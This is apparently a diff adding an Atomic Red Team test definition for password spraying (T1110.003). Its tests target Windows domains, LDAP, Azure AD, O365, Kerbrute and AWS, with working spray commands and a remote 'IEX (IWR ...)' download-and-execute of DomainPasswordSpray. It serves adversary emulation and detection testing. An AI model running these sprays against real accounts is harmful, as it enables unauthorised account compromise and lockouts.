@@ -1,0 +1,56 @@
+display_name: "Brute Force: Password Spraying"
+- name: Password Spray all Domain Users
+CAUTION! Be very careful to not exceed the password lockout threshold for users in the domain by running this test too frequently.
+This atomic attempts to map the IPC$ share on one of the Domain Controllers using a password of Spring2020 for each user in the %temp%\users.txt list.
+Any successful authentications will be printed to the screen with a message like "[*] username:password", whereas a failed auth will simply print a period.
+Use the input arguments to specify your own password to use for the password spray.
+See the "Windows FOR Loop Password Spraying Made Easy" blog by @OrOneEqualsOne for more details on how these spray commands work. https://medium.com/walmartlabs/windows-for-loop-password-spraying-made-easy-c8cd4ebb86b5
+password:
+description: The password to try for each user in users.txt
+List of domain users to password spray must exits at %temp%\users.txt
+@FOR /F %n in (%temp%\users.txt) do @echo | set/p=. & @net use %logonserver%\IPC$ /user:"%userdomain%\%n" "#{password}" 1>NUL 2>&1 && @echo [*] %n:#{password} && @net use /delete %logonserver%\IPC$ > NUL
+- name: Password Spray (DomainPasswordSpray)
+Perform a domain password spray using the DomainPasswordSpray tool. It will try a single password against all users in the domain
+https://github.com/dafthack/DomainPasswordSpray
+IEX (IWR 'https://raw.githubusercontent.com/dafthack/DomainPasswordSpray/94cb72506b9e2768196c8b6a4b7af63cebc47d88/DomainPasswordSpray.ps1' -UseBasicParsing); Invoke-DomainPasswordSpray -Password Spring2017 -Domain #{domain} -Force
+- name: Password spray all Active Directory domain users with a single password via LDAP against domain controller (NTLM or Kerberos)
+Attempt to brute force all Active Directory domain users with a single password (called "password spraying") on a domain controller, via LDAP, with NTLM or Kerberos
+description: single password we will attempt to auth with (if you need several passwords, then it is a bruteforce so see T1110.001)
+$password = '#{password}'
+$credz = new-object System.Net.NetworkCredential($user, $password, "#{domain}")
+Write-Host " [-] Attempting ${password} on account ${user}."
+Write-Host " [!] ${user}:${password} are valid credentials!"
+Write-Host "End of password spraying"
+- name: Password spray all Azure AD users with a single password
+Attempt to brute force all Azure AD users with a single password (called "password spraying") via AzureAD Powershell module.
+description: Single password we will attempt to auth with (if you need several passwords, then it is a bruteforce so see T1110.001)
+valid_password:
+description: Valid password to authenticate as valid_username in the <valid_ms_account>
+$PWord = ConvertTo-SecureString -String "#{valid_password}" -AsPlainText -Force
+$PWord = ConvertTo-SecureString -String "#{password}" -AsPlainText -Force
+Write-Host " [-] Attempting #{password} on account ${user}."
+Write-Host " [!] ${user}:#{password} are valid credentials!`r`n"
+Write-Host " [-] ${user}:#{password} invalid credentials.`r`n"
+- name: WinPwn - DomainPasswordSpray Attacks
+description: DomainPasswordSpray Attacks technique via function of WinPwn
+domainpassspray -consoleoutput -noninteractive -emptypasswords
+- name: Password Spray Invoke-DomainPasswordSpray Light
+Perform a domain password spray using the same core method of the [DomainPasswordSpray tool](https://github.com/dafthack/DomainPasswordSpray)
+This atomic test will attempt a single password against all users in a password list at $env:Temp\usersdpsLight.txt. You can create this file manually
+function Invoke-dpsLight ($Password, $userlist) {
+$Domain_check = New-Object System.DirectoryServices.DirectoryEntry($Domain, $User, $Password)
+Write-Host -ForegroundColor Green "Password found for User:$User Password:$Password"
+Invoke-dpsLight "#{password}" $env:Temp\usersdpsLight.txt
+- name: Password Spray Microsoft Online Accounts with MSOLSpray (Azure/O365)
+This test attempts to brute force a list of Microsoft Online (Azure/O365) users with a single password via the MSOLSpray Powershell module.
+description: Single password to try against the list of user accounts
+Invoke-MSOLSpray -UserList "#{user_list}" -Password "#{password}"
+- name: Password Spray using Kerbrute Tool
+Test a single password against a list of users
+passwordspray.txt must exist in PathToAtomicsFolder\..\ExternalPayloads
+if (test-path "PathToAtomicsFolder\..\ExternalPayloads\passwordspray.txt"){exit 0} else {exit 1}
+invoke-webrequest "https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1110.003/src/passwordspray.txt?raw=true" -outfile "PathToAtomicsFolder\..\ExternalPayloads\passwordspray.txt" -UseBasicParsing
+.\kerbrute.exe passwordspray --dc #{domaincontroller} -d #{domain} "PathToAtomicsFolder\..\ExternalPayloads\passwordspray.txt" password132
+- name: AWS - Password Spray an AWS using GoAWSConsoleSpray
+GoAWSConsoleSpray is a tool that can be used to spray AWS IAM Console Credentials in order to identify a valid login for a user account built by WhiteOakSecurity. For more details reagrding the tool, check - https://www.whiteoaksecurity.com/blog/goawsconsolespray-password-spraying-tool/
+go run main.go GoAWSConsoleSpray -a #{aws_account_id} -u PathToAtomicsFolder/T1110.003/src/aws_users.txt -p PathToAtomicsFolder/T1110.003/src/aws_passwords.txt
